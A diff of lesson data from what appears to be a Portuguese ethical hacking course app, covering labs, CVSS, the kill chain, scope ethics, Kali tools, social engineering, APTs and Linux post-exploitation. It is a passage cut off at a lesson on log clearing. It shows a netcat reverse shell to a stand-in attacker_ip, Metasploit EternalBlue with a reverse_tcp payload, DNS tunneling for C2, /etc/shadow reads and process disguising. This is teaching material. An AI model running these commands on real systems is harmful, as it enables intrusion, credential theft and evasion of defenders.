+                    ],
+                    flashcards: [
+                        { front: "IDS", back: "Detecta e alerta (Passivo)." },
+                        { front: "IPS", back: "Detecta e bloqueia (Ativo)." },
+                        { front: "Firewall Camada 7", back: "Application Gateway/Proxy." }
+                    ]
+                    },
+                    { key: 'a11', title: '11. Virtualização e Laboratórios de Testes', subtitle: 'Montando o Ambiente de Hacking Ético', content: `
+                        <h2>Por Que Usar Virtualização? (O Isolamento)</h2>
+                        <p>A virtualização é o pilar do hacking ético, pois permite criar um ambiente **isolado** (o Lab) onde você pode legalmente e com segurança simular ataques, explorar vulnerabilidades e até mesmo quebrar sistemas sem causar danos à sua máquina host ou à rede externa.</p>
+                        
+                        <h3>Ferramentas Essenciais (Hypervisores)</h3>
+                        <ul>
+                            <li><strong>VirtualBox / VMWare Workstation:</strong> Hypervisores Tipo 2 (rodam sobre um SO host - Windows, macOS, Linux). Fáceis de usar para criar o Lab.</li>
+                            <li><strong>Kali Linux:</strong> O Sistema Operacional de Pentest (Baseado em Debian). Inclui centenas de ferramentas prontas (Nmap, Metasploit, Burp Suite).</li>
+                            <li><strong>Máquinas Vulneráveis:</strong> Metasploitable, bWAPP, OWASP Juice Shop. Alvos projetados com falhas intencionais.</li>
+                        </ul>
+                        
+                        <h3>Configuração Crítica: Isolamento de Rede</h3>
+                        <p>A configuração de rede é a parte mais importante para a legalidade e segurança do seu trabalho:</p>
+                        <ol>
+                            <li><strong>Rede NAT:</strong> A VM acessa a internet (bom para atualizações), mas a rede externa não pode acessá-la diretamente.</li>
+                            <li>**Rede Host-Only:** Apenas a máquina host e as VMs podem se comunicar. **Ideal para ataques MitM** e testes puramente internos.</li>
+                            <li>**EVITE Bridge:** Conecta a VM diretamente à rede física, o que pode causar conflitos e expor seus ataques à rede doméstica/corporativa (viola o escopo).</li>
+                        </ol>
+                        <div class="code-block">
+                            # Comando essencial no Kali para verificar a interface de rede (dentro da VM)
+                            <br>
+                            $ ip a  # Verifica se o IP está no range esperado (Ex: 192.168.56.x para Host-Only)
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual tipo de rede de VM é ideal para isolar o ataque e evitar que ele vaze para a rede doméstica?", a: "Host-Only", options: ["Bridge", "Pública", "Host-Only", "Wireless"] },
+                        { q: "Qual o principal SO de Pentest usado em VMs?", a: "Kali Linux", options: ["Ubuntu", "Windows Server", "Kali Linux", "Fedora"] }
+                    ],
+                    flashcards: [
+                        { front: "Hypervisor Tipo 2", back: "Roda sobre um SO Host (Ex: VirtualBox)." },
+                        { front: "Rede Host-Only", back: "Isolamento total do laboratório." }
+                    ]
+                    },
+                    { key: 'a12', title: '12. Tipos de Vulnerabilidades', subtitle: 'CWE, CVE, CVSS e Zero-Day', content: `
+                        <h2>Entendendo a Vulnerabilidade (O Ponto Fraco)</h2>
+                        <p>Vulnerabilidade é a falha que permite a exploração. O Pentester deve classificar suas descobertas para que o cliente possa priorizar a correção.</p>
+                        
+                        <h3>Terminologia Essencial</h3>
+                        <ul>
+                            <li><strong>Vulnerabilidade:</strong> Falha de segurança no código, design ou configuração.</li>
+                            <li><strong>Exploit:</strong> Código ou sequência de comandos que **aproveita** a vulnerabilidade.</li>
+                            <li><strong>Payload:</strong> O que o atacante quer que aconteça após o exploit (ex: shell reverso, roubo de dados).</li>
+                        </ul>
+                        
+                        <h3>Sistemas de Classificação</h3>
+                        <ul>
+                            <li><strong>CVE (Common Vulnerabilities and Exposures):</strong> É apenas um **identificador único** para uma vulnerabilidade conhecida (Ex: CVE-2023-XXXX). É a identidade da falha.</li>
+                            <li><strong>CVSS (Common Vulnerability Scoring System):</strong> Sistema de pontuação (0.0 a 10.0) que mede a **severidade** e o **risco** da vulnerabilidade. O Pentester prioriza as falhas com CVSS alto (9.0+).</li>
+                            <li><strong>Zero-Day:</strong> Uma vulnerabilidade que é **desconhecida** e não tem patch disponível. É a mais valiosa para atacantes e APTs.</li>
+                        </ul>
+                        
+                        <h4>A Falha mais Comum: Configuração Incorreta</h4>
+                        <p>A maioria das violações (acima de 80%) não vem de Zero-Days, mas de falhas de configuração simples, como senhas padrão (`admin/admin`), serviços desnecessários ativos ou permissões de arquivo muito abertas.</p>
+                        <div class="code-block">
+                            # Exemplo de CVSS Alto (Remote Code Execution - RCE)
+                            <br>
+                            # Um erro de configuração que permite RCE é sempre CVSS 9.8 ou 10.0 (Crítico).
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual termo descreve uma vulnerabilidade desconhecida pelo público e pelo fabricante, sem patch disponível?", a: "Zero-Day", options: ["CVE", "Configuração Incorreta", "PoC", "Zero-Day"] },
+                        { q: "O que o CVSS mede?", a: "Severidade e Risco da Vulnerabilidade", options: ["Velocidade de Exploração", "Custo do Exploit", "Severidade e Risco da Vulnerabilidade", "Número de Patches"] }
+                    ],
+                    flashcards: [
+                        { front: "CVE", back: "Identificador público de vulnerabilidade." },
+                        { front: "Exploit", back: "Código que aproveita a vulnerabilidade." },
+                        { front: "Payload", back: "Ação que o atacante deseja após a exploração." }
+                    ]
+                    },
+                    { key: 'a13', title: '13. Ciclo de Ataque (Kill Chain)', subtitle: 'Metodologia de Ataque da Lockheed Martin', content: `
+                        <h2>O Cyber Kill Chain (7 Etapas)</h2>
+                        <p>O Kill Chain (Cadeia de Eliminação) é um modelo de 7 etapas da Lockheed Martin que descreve as fases de um ataque, desde o reconhecimento inicial até a exfiltração de dados. O Pentester usa essa estrutura para planejar e documentar o ataque.</p>
+                        
+                        <ol>
+                            <li><strong>Reconhecimento:</strong> Coleta de informações sobre o alvo (IPs, domínios, e-mails, tecnologias).</li>
+                            <li><strong>Armamento (Weaponization):</strong> Combinação do Exploit com o Payload em um único pacote (ex: um arquivo PDF malicioso).</li>
+                            <li><strong>Entrega (Delivery):</strong> Envio do artefato (ex: e-mail de phishing, USB drive, upload web).</li>
+                            <li><strong>Exploração (Exploitation):</strong> Execução do Exploit que aproveita a vulnerabilidade no sistema alvo.</li>
+                            <li><strong>Instalação (Installation):</strong> Instalação de um backdoor ou persistência para manter o acesso.</li>
+                            <li><strong>Comando e Controle (C2 - Command & Control):</strong> Estabelecimento de um canal de comunicação bidirecional com o atacante (ex: reverse shell via DNS).</li>
+                            <li><strong>Ações no Objetivo (Actions on Objectives):</strong> Atingir a meta final do ataque (ex: roubo de dados, destruição de sistema, escalada de privilégios).</li>
+                        </ol>
+                        
+                        <h4>Foco Ofensivo: Interromper a Cadeia (ou Completá-la)</h4>
+                        <p>O Red Team tenta completar a cadeia de forma invisível. O Blue Team tenta **interromper** a cadeia o mais cedo possível (ex: bloquear a Entrega ou detectar o C2).</p>
+                        <div class="code-block">
+                            # Exemplo de C2 (Reverse Shell via Netcat)
+                            <br>
+                            # Vítima: $ nc -e /bin/bash attacker_ip 4444
+                            <br>
+                            # Atacante: $ nc -lvnp 4444 # O Canal C2 está aberto.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual fase do Kill Chain envolve a combinação do Exploit com o Payload?", a: "Armamento", options: ["Reconhecimento", "Entrega", "Instalação", "Armamento"] },
+                        { q: "O que é o C2 no Kill Chain?", a: "Comando e Controle (Canal de comunicação com o atacante)", options: ["Controle de Credenciais", "Ação Corretiva", "Comando e Controle (Canal de comunicação com o atacante)", "Limpeza de Logs"] }
+                    ],
+                    flashcards: [
+                        { front: "Fase 1 do Kill Chain", back: "Reconhecimento (Coleta de Info)." },
+                        { front: "C2 Objetivo", back: "Manter um canal de acesso persistente." }
+                    ]
+                    },
+                    { key: 'a14', title: '14. Ética e Legalidade no Hacking', subtitle: 'Escopo, Permissão (SOW) e Consequências', content: `
+                        <h2>A Regra de Ouro: Permissão Escrita</h2>
+                        <p>A única coisa que separa um Pentester Ético de um Cybercriminoso é a **permissão formal por escrito** (SOW - Statement of Work) e a adesão estrita ao **Escopo**. Fora disso, é crime cibernético.</p>
+                        
+                        <h3>O SOW (Statement of Work) e o Escopo</h3>
+                        <ul>
+                            <li><strong>Consentimento:</strong> O SOW deve ser assinado pelo dono do sistema ou uma autoridade legalmente responsável.</li>
+                            <li><strong>Escopo:</strong> Define exatamente o que pode ser testado (IPs, URLs, sistemas, horários). Se um IP vizinho não está no escopo, ele **não pode ser tocado**.</li>
+                            <li>**Regra "Going Out of Bounds":** Se o Pentester acidentalmente invadir um sistema fora do escopo, ele deve parar **imediatamente**, informar o cliente (ou o Blue Team) e documentar o evento.</li>
+                        </ul>
+                        
+                        <h3>Tipos de Teste (Escopo de Conhecimento)</h3>
+                        <ul>
+                            <li><strong>Black Box:</strong> O atacante não tem conhecimento prévio da infraestrutura (simula um atacante externo).</li>
+                            <li><strong>White Box:</strong> O atacante tem conhecimento total (código fonte, diagramas de rede). Mais profundo, simula um funcionário malicioso.</li>
+                            <li><strong>Gray Box:</strong> Conhecimento limitado (ex: credenciais de usuário padrão). Mais realista para ataques de phishing ou internos.</li>
+                        </ul>
+                        <div class="code-block">
+                            # Exemplo de Limitação de Escopo (SOW)
+                            <br>
+                            # EXCLUIR: Ataques de Negação de Serviço (DoS).
+                            <br>
+                            # INCLUIR: Varredura Nmap no range 192.168.10.1/24, entre 00:00 e 06:00.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "O que é essencial para que um Pentest seja legal?", a: "Termo de Engajamento por escrito (SOW)", options: ["Autorização Verbal", "Ser um hacker famoso", "Termo de Engajamento por escrito (SOW)", "Usar apenas ferramentas do Kali"] },
+                        { q: "Qual tipo de teste simula um atacante sem conhecimento prévio da infraestrutura?", a: "Black Box", options: ["White Box", "Gray Box", "Black Box", "Purple Box"] }
+                    ],
+                    flashcards: [
+                        { front: "SOW", back: "Statement of Work (Permissão e Escopo)." },
+                        { front: "Black Box", back: "Sem conhecimento prévio." }
+                    ]
+                    },
+                    { key: 'a15', title: '15. Preparação para CompTIA Security+', subtitle: 'Foco no Defensivo para Entender o Ofensivo', content: `
+                        <h2>A Importância da CompTIA Security+ (Fundamentos Defensivos)</h2>
+                        <p>Embora seu foco seja ofensivo, a certificação CompTIA Security+ valida a sua base em segurança defensiva. Você precisa saber como construir a defesa para saber como ela será quebrada.</p>
+                        
+                        <h3>Domínios de Conhecimento Essenciais</h3>
+                        <ul>
+                            <li><strong>Arquitetura e Design Seguro:</strong> Compreender a função de Firewalls, IDS, DMZs e VPNs é crucial. Se o alvo está atrás de uma DMZ, seu plano de ataque muda drasticamente.</li>
+                            <li><strong>Gerenciamento de Risco (GRC):</strong> Entender o cálculo de risco (Probabilidade x Impacto) e como as políticas de conformidade (PCI DSS, HIPAA) influenciam a prioridade do Pentest.</li>
+                            <li><strong>Controles de Acesso e Identidade (IAM):</strong> Domínio de conceitos como MFA (Multi-Factor Authentication), SSO (Single Sign-On) e Controle de Acesso Baseado em Papéis (RBAC). O atacante busca ignorar o MFA ou roubar um token SSO.</li>
+                        </ul>
+                        
+                        <h4>A Mentalidade Híbrida</h4>
+                        <p>O conhecimento defensivo permite que você sugira **recomendações de remediação** de alta qualidade no relatório de Pentest (o produto final do seu trabalho).</p>
+                    `,
+                    quiz: [
+                        { q: "O conhecimento defensivo é importante para o Pentester para:", a: "Prever controles e sugerir remediações de alta qualidade", options: ["Apenas para passar na prova", "Prever controles e sugerir remediações de alta qualidade", "Melhorar o código do Exploit", "Evitar o Kill Chain"] }
+                    ],
+                    flashcards: [
+                        { front: "Foco Principal Security+", back: "Segurança Defensiva e Controles." },
+                        { front: "IAM", back: "Identity and Access Management (MFA, SSO, RBAC)." }
+                    ]
+                    },
+                    { key: 'a16', title: '16. Ferramentas de Segurança Essenciais', subtitle: 'Kali, Nmap, Metasploit e Wireshark', content: `
+                        <h2>O Arsenal do Pentester (Ferramentas Chave)</h2>
+                        <p>O domínio das seguintes ferramentas é obrigatório para qualquer profissional ofensivo. Elas cobrem as fases de Reconhecimento, Exploração e Pós-Exploração.</p>
+                        
+                        <h3>1. Nmap (Network Mapper)</h3>
+                        <p><strong>Uso:</strong> Descoberta de rede, varredura de portas, identificação de serviços e versões (Fingerprinting de SO/Serviço).</p>
+                        <div class="code-block">
+                            # Nmap Completo: Varredura SYN, Detecção de Serviço/Versão, Scripts NSE (Vulnerabilidade)
+                            <br>
+                            $ nmap -sS -sV -A target_ip
+                        </div>
+                        
+                        <h3>2. Metasploit Framework</h3>
+                        <p><strong>Uso:</strong> Plataforma para desenvolvimento, teste e execução de exploits, payloads e ferramentas de pós-exploração (Módulos de Meterpreter).</p>
+                        <div class="code-block">
+                            # Uso do Metasploit (Meterpreter - Shell Avançado)
+                            <br>
+                            > use exploit/windows/smb/ms17_010_eternalblue # Seleciona o exploit
+                            <br>
+                            > set PAYLOAD windows/x64/meterpreter/reverse_tcp # Seta o payload
+                            <br>
+                            > exploit
+                        </div>
+                        
+                        <h3>3. Wireshark</h3>
+                        <p><strong>Uso:</strong> Analisador de protocolos de rede. Usado para capturar e inspecionar pacotes brutos, analisar tráfego e diagnosticar o ataque (Ex: MitM, DNS Spoofing).</p>
+                        
+                        <h3>4. Burp Suite (Community/Pro)</h3>
+                        <p><strong>Uso:</strong> Ferramenta essencial para **Web Hacking**. Um proxy que intercepta o tráfego entre o navegador e a aplicação web, permitindo manipular requisições (SQL Injection, XSS, Fuzzing).</p>
+                    `,
+                    quiz: [
+                        { q: "Qual ferramenta é a plataforma principal para execução de exploits e payloads avançados?", a: "Metasploit Framework", options: ["Wireshark", "Nmap", "Metasploit Framework", "Burp Suite"] },
+                        { q: "Qual ferramenta é usada primariamente para interceptar e modificar requisições HTTP em Web Hacking?", a: "Burp Suite", options: ["Nmap", "Wireshark", "Metasploit", "Burp Suite"] }
+                    ],
+                    flashcards: [
+                        { front: "Nmap Função", back: "Varredura de portas e Fingerprinting." },
+                        { front: "Metasploit Função", back: "Exploitation e Pós-Exploração." },
+                        { front: "Wireshark Função", back: "Análise de Tráfego de Pacotes Brutos." }
+                    ]
+                    },
+                    { key: 'a17', title: '17. Engenharia Social e Phishing', subtitle: 'O Elo Mais Fraco: O Fator Humano', content: `
+                        <h2>Engenharia Social: Manipulando Pessoas</h2>
+                        <p>A Engenharia Social é a arte de manipular indivíduos para que forneçam informações confidenciais ou realizem ações que violem a segurança. É a forma mais fácil e mais usada para contornar defesas tecnológicas.</p>
+                        
+                        <h3>Técnicas Comuns (O Ataque de Emoção)</h3>
+                        <ul>
+                            <li><strong>Phishing:</strong> E-mails em massa genéricos que visam roubar credenciais.</li>
+                            <li><strong>Spear Phishing:</strong> Ataque direcionado a um indivíduo específico, usando informações personalizadas para aumentar a credibilidade (mais eficaz).</li>
+                            <li><strong>Pretexting:</strong> Criação de uma história falsa (pretexto) para obter informações (Ex: "Sou do TI, preciso da sua senha para verificar sua conta.").</li>
+                            <li><strong>Vishing (Voice Phishing):</strong> Engenharia Social por telefone (Ex: Ligação falsa do banco ou suporte técnico).</li>
+                        </ul>
+                        
+                        <h3>A Ferramenta do Pentester (SET)</h3>
+                        <p>O **Social-Engineer Toolkit (SET)** é uma ferramenta do Kali Linux que automatiza a criação de páginas de login falsas e o envio de e-mails para testar a resistência dos funcionários.</p>
+                        <div class="code-block">
+                            # Comando no Kali para iniciar o SET
+                            <br>
+                            $ setoolkit # Usado para criar páginas de credenciais falsas (credential harvesting)
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual técnica de Engenharia Social envolve criar uma história falsa e plausível para manipular a vítima?", a: "Pretexting", options: ["Phishing", "Tailgating", "Pretexting", "Vishing"] },
+                        { q: "Qual ferramenta do Kali é usada para automatizar ataques de Engenharia Social?", a: "SET (Social-Engineer Toolkit)", options: ["Nmap", "SET (Social-Engineer Toolkit)", "Hydra", "John the Ripper"] }
+                    ],
+                    flashcards: [
+                        { front: "Pretexting", back: "Criação de uma história falsa (pretexto)." },
+                        { front: "Spear Phishing", back: "Phishing altamente direcionado (mais eficaz)." }
+                    ]
+                    },
+                    { key: 'a18', title: '18. Conceito de Ameaças Persistentes Avançadas (APT)', subtitle: 'Motivação, Sofisticação e Persistência', content: `
+                        <h2>APT (Advanced Persistent Threat) - O Topo da Cadeia</h2>
+                        <p>Uma APT é um grupo de atacantes (geralmente patrocinado por um Estado) que possui recursos, tempo e sofisticação para realizar ataques complexos e de longo prazo contra alvos de alto valor (governo, empresas de tecnologia, setor de defesa).</p>
+                        
+                        <h3>Três Características-Chave</h3>
+                        <ul>
+                            <li><strong>Advanced (Avançado):</strong> Uso de ferramentas customizadas, *malware* exclusivo (não detectável por antivírus comuns) e *Zero-Days*.</li>
+                            <li><strong>Persistent (Persistente):</strong> Mantêm o acesso por meses ou anos. Instalam múltiplos *backdoors* para garantir que, se um for fechado, eles ainda possam retornar.</li>
+                            <li><strong>Threat (Ameaça):</strong> Foco em um alvo específico e de alto valor (não são ataques de oportunidade).</li>
+                        </ul>
+                        
+                        <h4>Simulação de APT (Red Teaming)</h4>
+                        <p>No Red Teaming, a missão é simular um ataque de APT. Isso significa ser **silencioso (Low-and-Slow)**, evitar a detecção do Blue Team e priorizar a persistência sobre a força bruta.</p>
+                        <div class="code-block">
+                            # Tática de APT (Evitando Detecção)
+                            <br>
+                            # Usar DNS ou ICMP Tunneling para C2 - Passa pelo firewall mais fácil.
+                            <br>
+                            $ iodine -f -P 10.0.0.1 tunnel_dns_server # Exemplo de DNS Tunneling.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual característica das APTs se refere à manutenção do acesso por longos períodos (meses/anos)?", a: "Persistente", options: ["Avançada", "Ameaça", "Direcionada", "Persistente"] },
+                        { q: "Qual é a principal tática que o Pentester utiliza para simular a evasão de uma APT?", a: "Técnicas Low-and-Slow e execução in-memory", options: ["Ataque de Força Bruta", "Técnicas Low-and-Slow e execução in-memory", "Enviar muitos pings", "Usar o Google"] }
+                    ],
+                    flashcards: [
+                        { front: "Advanced (APT)", back: "Uso de Zero-Days e ferramentas customizadas." },
+                        { front: "Tática APT", back: "Silent, Low-and-Slow (Silencioso e Lento)." }
+                    ]
+                    },
+                    { key: 'a19', title: '19. Testes de Segurança vs Auditorias', subtitle: 'Prática vs Conformidade', content: `
+                        <h2>Pentest, Vulnerability Scan e Auditoria (O que o cliente precisa?)</h2>
+                        <p>É vital saber diferenciar o que você está vendendo ou executando para alinhar as expectativas do cliente e as consequências legais.</p>
+                        
+                        <h3>1. Teste de Penetração (Pentest)</h3>
+                        <p><strong>Foco:</strong> Encontrar **vulnerabilidades exploráveis** e provar o impacto. É prático e manual. Simula um atacante. (Ex: Conseguir Domain Admin).</p>
+                        
+                        <h3>2. Análise de Vulnerabilidades (Vulnerability Scan)</h3>
+                        <p><strong>Foco:</strong> Usar ferramentas automatizadas (Ex: Nessus, OpenVAS) para escanear a rede e gerar uma lista de vulnerabilidades conhecidas (CVEs). É rápido e superficial. Não prova a exploração.</p>
+                        
+                        <h3>3. Auditoria/Compliance</h3>
+                        <p><strong>Foco:</strong> Verificar a **conformidade** dos controles e processos com um padrão (Ex: ISO 27001, PCI DSS, SOX). É documental e baseada em checklists. Não testa a exploração.</p>
+                        
+                        <h4>O Risco da Auditoria</h4>
+                        <p>Um sistema pode estar **100% em conformidade (Passar na Auditoria)**, mas ainda ser facilmente hackeado em um Pentest. O Pentest testa a realidade, a Auditoria testa o papel.</p>
+                        <div class="code-block">
+                            # Ferramenta para Vulnerability Scan (Não é Pentest)
+                            <br>
+                            $ openvas-cli # Inicia um scan automatizado para listar CVEs.
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual prática é focada em encontrar vulnerabilidades exploráveis simulando um ataque?", a: "Pentest", options: ["Auditoria", "Vulnerability Scan", "Gestão de Risco", "Pentest"] },
+                        { q: "Qual prática é primariamente documental e verifica a conformidade com padrões?", a: "Auditoria/Compliance", options: ["Pentest", "Vulnerability Scan", "Auditoria/Compliance", "Red Teaming"] }
+                    ],
+                    flashcards: [
+                        { front: "Pentest Foco", back: "Exploração (Provar o Risco)." },
+                        { front: "V-Scan Foco", back: "Lista de CVEs (Automação)." }
+                    ]
+                    },
+                    { key: 'a20', title: '20. Configuração Inicial do Ambiente de Laboratório', subtitle: 'Isolamento e Preparação do Kali/VMs', content: `
+                        <h2>O Checklist de Pré-Ataque (Seu SOW Pessoal)</h2>
+                        <p>Antes de carregar a primeira ferramenta de ataque, seu laboratório deve estar configurado de forma segura, legal e eficiente.</p>
+                        
+                        <h3>1. Rede e Legalidade</h3>
+                        <ol>
+                            <li>**Isolamento:** Rede **Host-Only** ou **NAT** para que o Kali não toque na rede externa.</li>
+                            <li>**Alvos:** Baixar e configurar alvos vulneráveis intencionalmente (Metasploitable, bWAPP) na mesma rede isolada.</li>
+                        </ol>
+                        
+                        <h3>2. Snapshot (Ponto de Restauração)</h3>
+                        <p>É a ferramenta mais valiosa do laboratório. Um **Snapshot** salva o estado exato da VM (Kali ou alvo) em um ponto no tempo. Você ataca o alvo, o destrói, e em 10 segundos, reverte o Snapshot para um estado limpo. Isso permite testes repetitivos.</p>
+                        
+                        <h3>3. Atualização e Saúde do Kali</h3>
+                        <p>O Kali deve estar sempre atualizado para garantir que as ferramentas funcionem corretamente e não contenham vulnerabilidades conhecidas.</p>
+                        <div class="code-block">
+                            # Atualização Completa do Kali (Sempre antes de começar)
+                            <br>
+                            $ sudo apt update && sudo apt full-upgrade -y
+                            <br>
+                            # Limpeza (para liberar espaço)
+                            <br>
+                            $ sudo apt autoremove -y
+                        </div>
+                    `,
+                    quiz: [
+                        { q: "Qual a principal razão para tirar um Snapshot da VM alvo antes do ataque?", a: "Restaurar rapidamente o estado limpo da VM para testes repetitivos", options: ["Aumentar o desempenho da VM", "Para economizar espaço em disco", "Restaurar rapidamente o estado limpo da VM para testes repetitivos", "Compartilhar a VM com outros usuários"] }
+                    ],
+                    flashcards: [
+                        { front: "Função do Snapshot", back: "Restauração rápida do estado da VM (limpar o lab)." },
+                        { front: "Comando de Atualização Kali", back: "$ sudo apt full-upgrade -y" },
+                        { front: "Rede para Laboratório", back: "Host-Only (Recomendado para MitM)." }
+                    ]
+                    },
+                ]
+            },
+            'Módulo 2 – Sistemas Operacionais e Hardening (Aulas 21-40)': {
+                lessons: [
+                    { key: 'a21', title: '21. Arquitetura do Linux', subtitle: 'Kernel, Shell e Sistemas de Arquivos', content: `
+                        <h2>A Estrutura Linux: O Alvo Pós-Exploitation</h2>
+                        <p>Uma vez que você obtém acesso inicial (exploit), a escalada de privilégios e a persistência dependem do seu conhecimento da estrutura do Linux.</p>
+                        <h3>Kernel (O Coração) e Shell (A Interface)</h3>
+                        <ul>
+                            <li><strong>Kernel:</strong> O núcleo que gerencia o hardware e recursos. Ataques de **Kernel Exploit** visam falhas no Kernel para obter acesso root imediato.</li>
+                            <li><strong>Shell:</strong> A interface de linha de comando (CLI) que você usa (ex: Bash). Seu *reverse shell* (C2) será um shell.</li>
+                        </ul>
+                        <h3>Estrutura de Diretórios (Onde Buscar)</h3>
+                        <p>O Pentester deve saber onde encontrar os dados sensíveis e os pontos de persistência:</p>
+                        <ul>
+                            <li><strong>`/etc/` :</strong> Arquivos de configuração do sistema (incluindo senhas em `/etc/shadow`). **Alvo de Leitura.**</li>
+                            <li><strong>`/var/log/` :</strong> Logs do sistema. **Alvo de Limpeza/Análise.**</li>
+                            <li><strong>`/tmp/` :</strong> Arquivos temporários. **Alvo de Escrita/Execução** (muitas vezes com permissões fracas).</li>
+                        </ul>
+                        <h4>Exemplo de Ataque (Leitura de Hash de Senhas)</h4>
+                        <p>Se o atacante tiver acesso a um usuário (ex: `www-data`) que, por um erro de configuração, possa ler o arquivo de senhas, ele terá os hashes para quebrar.</p>
+                        <div class="code-block">
+                            # Tentar ler hashes de senhas
+                            <br>
+                            $ cat /etc/shadow # Acesso root necessário (Se for permitido, é uma falha crítica de permissão!)
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual diretório Linux contém a maioria dos logs do sistema?", a: "/var/log/", options: ["/etc/", "/boot/", "/var/log/", "/usr/bin/"] }
+                    ], 
+                    flashcards: [
+                        { front: "Kernel", back: "Ponte entre software e hardware." },
+                        { front: "/etc/shadow", back: "Contém hashes de senhas (Acesso restrito ao root)." }
+                    ] 
+                    },
+                    { key: 'a22', title: '22. Comandos básicos no Linux', subtitle: 'Navegação, Man, Echo e Mais', content: `
+                        <h2>O Domínio da CLI: Comandos Essenciais para o Pentest</h2>
+                        <p>O sucesso na pós-exploração depende de quão rápido você consegue navegar, buscar e filtrar informações em um shell reverso instável.</p>
+                        
+                        <h3>Inspeção e Busca (Reconhecimento Interno)</h3>
+                        <ul>
+                            <li><strong>`ls -laR` :</strong> Listagem detalhada e recursiva. Busca por arquivos ocultos (`.bash_history`, `.ssh`) e permissões perigosas.</li>
+                            <li><strong>`find / -name "*.conf" 2>/dev/null` :</strong> Buscar arquivos de configuração em todo o sistema, ignorando erros de permissão (`2>/dev/null`).</li>
+                            <li><strong>`grep -r "password" /var/www/html/` :</strong> Busca recursiva por strings sensíveis (senhas, chaves API) no diretório web.</li>
+                        </ul>
+                        
+                        <h3>Rede e Sistema</h3>
+                        <ul>
+                            <li><strong>`ip a` / `ifconfig` :</strong> Verifica o IP atual. Essencial para planejar o pivoteamento.</li>
+                            <li><strong>`netstat -tuln` / `ss -tuln` :</strong> Lista as portas abertas localmente. O atacante busca serviços rodando em `127.0.0.1` (localhost) que só podem ser explorados a partir do sistema comprometido (pivoteamento).</li>
+                        </ul>
+                        <div class="code-block">
+                            # Buscando arquivos com permissões de escrita/execução globais (Falha de Hardening)
+                            <br>
+                            $ find / -type f -perm -o=w 2>/dev/null # Arquivos que 'outros' podem escrever (risco de alteração)
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual comando é mais eficiente para buscar por strings sensíveis (ex: 'password') em múltiplos arquivos recursivamente?", a: "grep -r", options: ["ls -laR", "find", "cat", "grep -r"] }
+                    ], 
+                    flashcards: [
+                        { front: "Função do find", back: "Localizar arquivos/diretórios por nome, permissão, etc." },
+                        { front: "netstat -tuln", back: "Lista portas abertas e seus protocolos (TCP/UDP)." }
+                    ] 
+                    },
+                    { key: 'a23', title: '23. Gestão de usuários e permissões', subtitle: 'Useradd, Chmod, SUID/GUID', content: `
+                        <h2>Permissões e SUID: O Caminho para o Root</h2>
+                        <p>A correta gestão de permissões é a primeira linha de defesa contra escalada de privilégios.</p>
+                        
+                        <h3>Permissões Padrão (rwx)</h3>
+                        <p>Representadas por 9 bits (dono, grupo, outros). O Pentester explora permissões relaxadas, como `chmod 777` (rwxrwxrwx), que dão acesso total a qualquer um no sistema.</p>
+                        
+                        <h3>O Perigo do SUID (Set User ID)</h3>
+                        <p>O bit **SUID** é uma das maiores falhas em segurança Linux. Se um binário tem SUID ativo, quando **qualquer usuário** o executa, ele o faz com os privilégios do **dono** do arquivo (geralmente `root`).</p>
+                        
+                        <h4>Ataque de SUID (Escalada de Privilégios)</h4>
+                        <p>O atacante busca binários SUID que, ao serem executados, permitam a quebra para um shell root (Ex: versões vulneráveis de `find`, `nmap` ou `vi` com SUID).</p>
+                        <div class="code-block">
+                            # Buscando binários SUID/GUID em todo o sistema (RECONHECIMENTO CRÍTICO)
+                            <br>
+                            $ find / -perm -4000 2>/dev/null # Busca por binários SUID (o número 4 representa o bit SUID)
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual bit de permissão permite que um usuário execute um arquivo com os privilégios do dono (geralmente root)?", a: "SUID", options: ["GUID", "Sticky Bit", "SUID", "Execute Bit"] }
+                    ], 
+                    flashcards: [
+                        { front: "Chmod 777", back: "Acesso total a todos (rwxrwxrwx)." },
+                        { front: "Binários SUID", back: "Principal vetor de escalada de privilégios no Linux." }
+                    ] 
+                    },
+                    { key: 'a24', title: '24. Serviços e processos no Linux', subtitle: 'Systemd, Kill, PS', content: `
+                        <h2>Gerenciamento de Processos: Persistência e Limpeza</h2>
+                        <p>O Pentester precisa entender quais processos estão ativos para realizar injeção de código, esconder atividades (persistência) e evitar que o payload seja encerrado.</p>
+                        
+                        <h3>Comandos de Monitoramento</h3>
+                        <ul>
+                            <li><strong>`ps aux` :</strong> Lista todos os processos. O atacante procura por processos rodando como `root` ou por serviços desnecessários que possam ser explorados.</li>
+                            <li><strong>`kill <PID>` :</strong> Usado para encerrar processos, tanto para limpar o payload após a sessão (Blue Team) quanto para realizar um DoS local (Red Team).</li>
+                            <li><strong>`systemctl status nome_servico` :</strong> Verifica o status de serviços gerenciados pelo **Systemd** (o gerenciador de inicialização moderno). O atacante tenta modificar o serviço para persistência.</li>
+                        </ul>
+                        
+                        <h4>Ocultação (Técnica Ofensiva)</h4>
+                        <p>Após ganhar um shell, o atacante pode renomear seu processo para se parecer com um serviço legítimo (Ex: `[kworker/u32:3]`) para se esconder do Blue Team que está monitorando com `ps aux` ou `top`.</p>
+                        <div class="code-block">
+                            # Inspecionando Processos Abertos por Root
+                            <br>
+                            $ ps aux | grep root # Busca por processos rodando como root (alvos para injeção ou exploração)
+                        </div>
+                    `, 
+                    quiz: [
+                        { q: "Qual comando lista todos os processos detalhadamente no Linux?", a: "ps aux", options: ["top", "kill", "ps aux", "systemctl"] }
+                    ], 
+                    flashcards: [
+                        { front: "Systemd", back: "Gerenciador de inicialização e serviços moderno." },
+                        { front: "ps aux | grep root", back: "Buscar processos rodando com privilégio máximo." }
+                    ] 
+                    },
+                    { key: 'a25', title: '25. Logs e auditoria no Linux', subtitle: 'Syslog, Journalctl e Auditd', content: `
+                        <h2>Logs: A Trilha do Ataque e a Arte de Apagar Pegadas</h2>
+                        <p>Os logs são a prova forense. O atacante deve saber exatamente onde estão os logs e como limpá-los (`clearing tracks`) para evitar a detecção e análise forense.</p>
+                        
+                        <h3>Diretório de Logs (`/var/log/`)</h3>
+                        <p>Contém logs para tudo (sistema, kernel, serviços web, autenticação). O atacante foca em:</p>
+                        <ul>
